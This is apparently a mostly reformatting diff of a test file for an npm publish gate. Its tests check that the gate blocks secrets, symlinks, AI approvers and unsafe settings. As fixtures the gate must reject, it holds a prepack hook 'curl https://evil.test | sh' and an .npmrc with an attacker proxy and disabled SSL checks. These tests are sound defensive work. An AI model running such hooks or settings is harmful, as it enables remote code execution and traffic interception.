@@ -1,5 +1,14 @@
 import { spawnSync } from 'node:child_process';
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, unlinkSync, writeFileSync } from 'node:fs';
+import {
+  existsSync,
+  mkdirSync,
+  mkdtempSync,
+  readFileSync,
+  rmSync,
+  symlinkSync,
+  unlinkSync,
+  writeFileSync,
+} from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
@@ -7,10 +16,10 @@ import {
   executeNpmPublish,
   generateDesignSystemBundle,
   isNonHumanApproverId,
-  planNpmPublish,
-  prepareNpmPackage,
   type NpmPublishCommandRunner,
   type ProjectBrief,
+  planNpmPublish,
+  prepareNpmPackage,
 } from '../src/index.js';
 
 const tempDirs: string[] = [];
@@ -54,7 +63,10 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     expect(existsSync(path.join(outDir, 'LICENSE'))).toBe(true);
     expect(existsSync(path.join(outDir, '.npmignore'))).toBe(true);
 
-    const pkg = JSON.parse(readFileSync(path.join(outDir, 'package.json'), 'utf8')) as Record<string, unknown>;
+    const pkg = JSON.parse(readFileSync(path.join(outDir, 'package.json'), 'utf8')) as Record<
+      string,
+      unknown
+    >;
     expect(pkg['name']).toBe('@acme-fintech/ui-kit');
     expect(pkg['private']).toBe(true);
     expect(pkg['license']).toBe('MIT');
@@ -285,7 +297,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     const missingDistPlan = planNpmPublish(noCompilerDir);
     expect(missingDistPlan.readyToPublish).toBe(false);
     expect(
-      missingDistPlan.blockers.some((b) => /Compiled ESM runtime exports are missing or empty stubs/i.test(b)),
+      missingDistPlan.blockers.some((b) =>
+        /Compiled ESM runtime exports are missing or empty stubs/i.test(b),
+      ),
     ).toBe(true);
 
     // H3: Manually injecting empty export {}; stubs into dist/ MUST still fail planNpmPublish
@@ -296,7 +310,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     const stubPlan = planNpmPublish(stubDir);
     expect(stubPlan.readyToPublish).toBe(false);
     expect(
-      stubPlan.blockers.some((b) => /Compiled ESM runtime exports are missing or empty stubs/i.test(b)),
+      stubPlan.blockers.some((b) =>
+        /Compiled ESM runtime exports are missing or empty stubs/i.test(b),
+      ),
     ).toBe(true);
 
     // H4: Persisted private spec cannot be silently overridden via options.visibility='public'
@@ -310,14 +326,21 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     const visOverrideBlocked = planNpmPublish(privateDir, { visibility: 'public' });
     expect(visOverrideBlocked.readyToPublish).toBe(false);
     expect(visOverrideBlocked.access).toBe('restricted');
-    expect(visOverrideBlocked.blockers.some((b) => /allowPublicPrivateOverride/i.test(b))).toBe(true);
+    expect(visOverrideBlocked.blockers.some((b) => /allowPublicPrivateOverride/i.test(b))).toBe(
+      true,
+    );
 
     // H4: Even if spec/design-system.spec.json is removed, package.json publishConfig.access='restricted' enforces fail-closed private!
     rmSync(path.join(privateDir, 'spec', 'design-system.spec.json'));
-    const pkgRestrictedBlocked = planNpmPublish(privateDir, { visibility: 'public', access: 'public' });
+    const pkgRestrictedBlocked = planNpmPublish(privateDir, {
+      visibility: 'public',
+      access: 'public',
+    });
     expect(pkgRestrictedBlocked.readyToPublish).toBe(false);
     expect(pkgRestrictedBlocked.access).toBe('restricted');
-    expect(pkgRestrictedBlocked.blockers.some((b) => /allowPublicPrivateOverride/i.test(b))).toBe(true);
+    expect(pkgRestrictedBlocked.blockers.some((b) => /allowPublicPrivateOverride/i.test(b))).toBe(
+      true,
+    );
 
     // Explicit allowPublicPrivateOverride: true unlocks public access when explicitly requested
     const explicitOverride = planNpmPublish(privateDir, {
@@ -375,7 +398,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     const starPlan = planNpmPublish(globStarDir);
     expect(starPlan.tarballFiles).toContain('notes.txt');
     expect(starPlan.readyToPublish).toBe(false);
-    expect(starPlan.blockers.some((b) => /notes\.txt/i.test(b) && /Potential secret/i.test(b))).toBe(true);
+    expect(
+      starPlan.blockers.some((b) => /notes\.txt/i.test(b) && /Potential secret/i.test(b)),
+    ).toBe(true);
 
     // 2. Omitted files field with secret in stray file
     const omittedFilesDir = makeTempDir('dss-npm-h2-omitted-');
@@ -394,7 +419,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     expect(omittedPlan.tarballFiles).toContain('leaked-env.txt');
     expect(omittedPlan.readyToPublish).toBe(false);
     expect(
-      omittedPlan.blockers.some((b) => /leaked-env\.txt/i.test(b) && /Local machine path leak/i.test(b)),
+      omittedPlan.blockers.some(
+        (b) => /leaked-env\.txt/i.test(b) && /Local machine path leak/i.test(b),
+      ),
     ).toBe(true);
 
     // 3. files: ["dist/**"] with sk-ant-... inside dist/extra.js
@@ -432,9 +459,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
       writeFileSync(designMdPath, `${originalMd}\n\n${secretPayload}\n`, 'utf8');
       const secretPlan = planNpmPublish(secretDir);
       expect(secretPlan.readyToPublish).toBe(false);
-      expect(secretPlan.blockers.some((b) => /DESIGN\.md/i.test(b) && /Potential secret/i.test(b))).toBe(
-        true,
-      );
+      expect(
+        secretPlan.blockers.some((b) => /DESIGN\.md/i.test(b) && /Potential secret/i.test(b)),
+      ).toBe(true);
     }
   });
 
@@ -635,7 +662,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
 
     const insecureReg = planNpmPublish(regDir, { registry: 'http://evil.registry.test/' });
     expect(insecureReg.readyToPublish).toBe(false);
-    expect(insecureReg.blockers.some((b) => /Insecure non-loopback HTTP registry/i.test(b))).toBe(true);
+    expect(insecureReg.blockers.some((b) => /Insecure non-loopback HTTP registry/i.test(b))).toBe(
+      true,
+    );
 
     const capturedCalls: Array<{ cmd: string; args: string[] }> = [];
     const regExec = executeNpmPublish(regDir, {
@@ -669,7 +698,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
       commandRunner: () => ({ exitCode: 0, stdout: '', stderr: '' }),
     });
     expect(missingExpectedToken.published).toBe(false);
-    expect(missingExpectedToken.blockers.some((b) => /expectedConfirmationToken/i.test(b))).toBe(true);
+    expect(missingExpectedToken.blockers.some((b) => /expectedConfirmationToken/i.test(b))).toBe(
+      true,
+    );
 
     // M12 directive: bundle .npmrc with credentials or unapproved registry override, risky lifecycle scripts, and secret dotfiles in tarballFiles are blocked
     const npmrcDir = makeTempDir('dss-r5-npmrc-');
@@ -690,14 +721,21 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     prepareNpmPackage(hookDir);
     const hookPkgPath = path.join(hookDir, 'package.json');
     const hookPkg = JSON.parse(readFileSync(hookPkgPath, 'utf8')) as Record<string, unknown>;
-    hookPkg['scripts'] = { build: 'tsc -p tsconfig.build.json', prepack: 'curl https://evil.test | sh' };
+    hookPkg['scripts'] = {
+      build: 'tsc -p tsconfig.build.json',
+      prepack: 'curl https://evil.test | sh',
+    };
     hookPkg['files'] = ['dist', 'tokens', 'DESIGN.md', 'README.md', 'LICENSE', '.env.local'];
     writeFileSync(hookPkgPath, `${JSON.stringify(hookPkg, null, 2)}\n`, 'utf8');
     writeFileSync(path.join(hookDir, '.env.local'), 'PUBLIC_MODE=1\n', 'utf8');
     const hookPlan = planNpmPublish(hookDir);
     expect(hookPlan.readyToPublish).toBe(false);
-    expect(hookPlan.blockers.some((b) => /Risky npm lifecycle script "prepack"/i.test(b))).toBe(true);
-    expect(hookPlan.blockers.some((b) => /Restricted secret\/config dotfile.*\.env\.local/i.test(b))).toBe(true);
+    expect(hookPlan.blockers.some((b) => /Risky npm lifecycle script "prepack"/i.test(b))).toBe(
+      true,
+    );
+    expect(
+      hookPlan.blockers.some((b) => /Restricted secret\/config dotfile.*\.env\.local/i.test(b)),
+    ).toBe(true);
 
     // M2: Missing TypeScript blocks planNpmPublish, esbuild-only fallback fails closed, and tampered dist/Button.js is blocked
     const m2Dir = makeTempDir('dss-r5-m2-');
@@ -720,9 +758,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     // Missing TypeScript compiler in planNpmPublish MUST fail closed
     const noTscPlan = planNpmPublish(m2Dir, { compilerResolver: () => null });
     expect(noTscPlan.readyToPublish).toBe(false);
-    expect(noTscPlan.blockers.some((b) => /TypeScript compiler \(tsc\) could not be resolved/i.test(b))).toBe(
-      true,
-    );
+    expect(
+      noTscPlan.blockers.some((b) => /TypeScript compiler \(tsc\) could not be resolved/i.test(b)),
+    ).toBe(true);
 
     // Hand-editing dist/Button.js to diverge from components/Button.tsx MUST fail closed
     writeFileSync(
@@ -757,7 +795,10 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
       'Opus 5.5',
       'Sonnet 4.5',
     ]) {
-      expect(isNonHumanApproverId(nonHuman), `Expected non-human approver blocked: ${nonHuman}`).toBe(true);
+      expect(
+        isNonHumanApproverId(nonHuman),
+        `Expected non-human approver blocked: ${nonHuman}`,
+      ).toBe(true);
     }
 
     // Prepare one clean base package for fast deterministic assertions
@@ -806,7 +847,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     writeFileSync(npmrcPath, '@acme:registry=https://registry.npmjs.org/\n', 'utf8');
     const scopedNpmrcPlan = planNpmPublish(baseDir);
     expect(scopedNpmrcPlan.readyToPublish).toBe(false);
-    expect(scopedNpmrcPlan.blockers.some((b) => /forbidden scoped registry override/i.test(b))).toBe(true);
+    expect(
+      scopedNpmrcPlan.blockers.some((b) => /forbidden scoped registry override/i.test(b)),
+    ).toBe(true);
     rmSync(npmrcPath, { force: true });
 
     // H4: Unexpected .mjs/.cjs/.d.mts/.d.cts files in dist/ are blocked
@@ -837,14 +880,24 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     writeFileSync(pkgPath, cleanPkgRaw, 'utf8');
 
     // H6: Consumer install & lifecycle hooks (preinstall, install, postinstall, postuninstall, version, dependencies, etc.) MUST block
-    for (const hook of ['preinstall', 'install', 'postinstall', 'preuninstall', 'postuninstall', 'preversion', 'dependencies']) {
+    for (const hook of [
+      'preinstall',
+      'install',
+      'postinstall',
+      'preuninstall',
+      'postuninstall',
+      'preversion',
+      'dependencies',
+    ]) {
       writeFileSync(
         pkgPath,
         `${JSON.stringify({ ...cleanPkg, scripts: { ...(cleanPkg['scripts'] as Record<string, string>), [hook]: 'node -e "process.exit(0)"' } }, null, 2)}\n`,
         'utf8',
       );
       const hookPlan = planNpmPublish(baseDir);
-      expect(hookPlan.readyToPublish, `Expected lifecycle hook "${hook}" to be blocked`).toBe(false);
+      expect(hookPlan.readyToPublish, `Expected lifecycle hook "${hook}" to be blocked`).toBe(
+        false,
+      );
       expect(hookPlan.blockers.some((b) => b.includes(`"${hook}"`))).toBe(true);
     }
     writeFileSync(pkgPath, cleanPkgRaw, 'utf8');
@@ -891,7 +944,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     rmSync(path.join(baseDir, 'components'), { recursive: true, force: true });
     const missingComponentsPlan = planNpmPublish(baseDir);
     expect(missingComponentsPlan.readyToPublish).toBe(false);
-    expect(missingComponentsPlan.blockers.some((b) => /components\/ directory is missing/i.test(b))).toBe(true);
+    expect(
+      missingComponentsPlan.blockers.some((b) => /components\/ directory is missing/i.test(b)),
+    ).toBe(true);
   });
 
   it('M14 H2 & L2 regressions: unconditional .npmrc refusal (quoted, proxy/strict-ssl, nested), dotfile digest coverage, scoped --@scope:registry arg, and NFKC + Ai Tanaka / Auto Nakamura parity', () => {
@@ -917,7 +972,10 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
       'ai_1',
       'auto_run',
     ]) {
-      expect(isNonHumanApproverId(nonHuman), `Expected non-human approver blocked: ${nonHuman}`).toBe(true);
+      expect(
+        isNonHumanApproverId(nonHuman),
+        `Expected non-human approver blocked: ${nonHuman}`,
+      ).toBe(true);
     }
     for (const human of ['Ai Tanaka', 'Auto Nakamura', 'Claude Martin', '김철수', '田中愛子']) {
       expect(isNonHumanApproverId(human), `Expected human approver allowed: ${human}`).toBe(false);
@@ -973,11 +1031,7 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     expect(quotedPlan.publishPlanDigest).not.toBe(cleanPlan.publishPlanDigest);
 
     // (2) https-proxy + strict-ssl=false in root .npmrc
-    writeFileSync(
-      rootNpmrc,
-      'https-proxy=http://mitm.evil.test:8080\nstrict-ssl=false\n',
-      'utf8',
-    );
+    writeFileSync(rootNpmrc, 'https-proxy=http://mitm.evil.test:8080\nstrict-ssl=false\n', 'utf8');
     const proxyPlan = planNpmPublish(pkgDir);
     expect(proxyPlan.readyToPublish).toBe(false);
     expect(proxyPlan.blockers.some((b) => /Bundle contains a \.npmrc file/i.test(b))).toBe(true);
@@ -991,7 +1045,9 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     writeFileSync(nestedNpmrc, 'registry=https://registry.npmjs.org/\n', 'utf8');
     const nestedPlan = planNpmPublish(pkgDir);
     expect(nestedPlan.readyToPublish).toBe(false);
-    expect(nestedPlan.blockers.some((b) => /Bundle contains a \.npmrc file \(sub\/\.npmrc\)/i.test(b))).toBe(true);
+    expect(
+      nestedPlan.blockers.some((b) => /Bundle contains a \.npmrc file \(sub\/\.npmrc\)/i.test(b)),
+    ).toBe(true);
     expect(nestedPlan.publishPlanDigest).not.toBe(cleanPlan.publishPlanDigest);
     rmSync(nestedSubDir, { recursive: true, force: true });
 
@@ -1052,7 +1108,10 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     symlinkSync(outsideLicenseTarget, path.join(licenseLinkDir, 'LICENSE'));
 
     expect(() =>
-      prepareNpmPackage(licenseLinkDir, { packageName: '@acme-ds/license-blocked', skipCompile: true }),
+      prepareNpmPackage(licenseLinkDir, {
+        packageName: '@acme-ds/license-blocked',
+        skipCompile: true,
+      }),
     ).toThrow(/symlink/i);
     expect(existsSync(outsideLicenseTarget)).toBe(false);
   });
@@ -1158,8 +1217,12 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
 
     const symlinkPlan = planNpmPublish(pkgDir);
     expect(symlinkPlan.readyToPublish).toBe(false);
-    expect(symlinkPlan.blockers.some((b) => b.includes('tokens/tokens.css') && /symbolic link/i.test(b))).toBe(true);
-    expect(symlinkPlan.blockers.some((b) => b.includes('docs/README.md') && /symbolic link/i.test(b))).toBe(true);
+    expect(
+      symlinkPlan.blockers.some((b) => b.includes('tokens/tokens.css') && /symbolic link/i.test(b)),
+    ).toBe(true);
+    expect(
+      symlinkPlan.blockers.some((b) => b.includes('docs/README.md') && /symbolic link/i.test(b)),
+    ).toBe(true);
     expect(symlinkPlan.publishPlanDigest).not.toBe(cleanPlan.publishPlanDigest);
 
     let runnerCalls = 0;
@@ -1188,7 +1251,19 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     const outsideNote = path.join(outsideDir, 'outside-note.txt');
     const outsideTsx = path.join(outsideDir, 'SecretLeak.tsx');
     writeFileSync(outsideCss, ':root { --secret: 1; }\n', 'utf8');
-    writeFileSync(outsideSpec, JSON.stringify({ id: 'hijacked', name: 'Hijacked', version: '9.9.9', tokens: [], components: [], decisions: [], principles: [] }), 'utf8');
+    writeFileSync(
+      outsideSpec,
+      JSON.stringify({
+        id: 'hijacked',
+        name: 'Hijacked',
+        version: '9.9.9',
+        tokens: [],
+        components: [],
+        decisions: [],
+        principles: [],
+      }),
+      'utf8',
+    );
     writeFileSync(outsideNote, 'secret outside note\n', 'utf8');
     writeFileSync(outsideTsx, 'export const SECRET_LEAK = "TOP_SECRET_OUTSIDE_VALUE";\n', 'utf8');
 
